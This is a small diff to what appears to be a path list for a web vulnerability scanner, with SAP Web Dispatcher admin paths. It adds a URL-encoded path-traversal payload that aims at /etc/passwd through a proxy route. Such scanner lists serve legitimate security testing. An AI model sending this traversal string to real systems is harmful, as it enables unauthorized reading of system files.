@@ -7,3 +7,5 @@
 /proxy
 /sap/wdisp/admin/public/default.html
 /inormalydonotexist
+/{{rand_base(8)}}
+/{{proxy}}/..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd
